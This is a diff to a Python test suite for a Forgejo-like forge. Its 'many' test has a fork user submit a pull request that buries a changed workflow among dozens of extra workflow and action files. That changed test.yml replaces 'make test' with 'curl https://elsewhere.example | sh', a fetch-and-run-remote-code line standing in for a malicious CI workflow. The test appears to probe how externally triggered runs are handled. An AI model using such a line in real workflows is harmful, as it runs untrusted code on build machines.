@@ -277,7 +277,7 @@ class Acting(example.Example):
             self.until(lambda name=name: [r for r in self.runs(name) if r["event"].startswith("pull_request")], "no run from outside")
 
     def many(self):
-        """Cleo changes more workflows than one page shows. The one that runs is the last of them."""
+        """Cleo changes more files of workflows and actions than one page names. The one that runs is the last of the workflows."""
         self.with_machine("many", [("test.yml", SIMPLE)])
         self.finish_first("many")
         self.ask("cleo", "POST", "repos/ada/many/forks", {}, 202)
@@ -286,6 +286,7 @@ class Acting(example.Example):
         encoded = lambda text: base64.b64encode(text.encode()).decode()
         files = [{"operation": "create", "path": f".forgejo/workflows/a{n:02}.yml", "content": encoded(BY_HAND)} for n in range(25)]
         files.append({"operation": "update", "path": ".forgejo/workflows/test.yml", "sha": old["sha"], "content": encoded(SIMPLE.replace("make test", "curl https://elsewhere.example | sh"))})
+        files += [{"operation": "create", "path": f"parts/{n:03}/action.yml", "content": encoded("name: Part\n")} for n in range(100)]
         self.ask("cleo", "POST", "repos/cleo/many/contents", {"files": files, "branch": "main", "new_branch": "faster", "message": "Many workflows"}, 201)
         self.ask("cleo", "POST", "repos/ada/many/pulls", {"title": "Many workflows", "head": "cleo:faster", "base": "main"}, 201)
         self.until(lambda: [r for r in self.runs("many") if r["event"] == "pull_request"], "no run from outside")
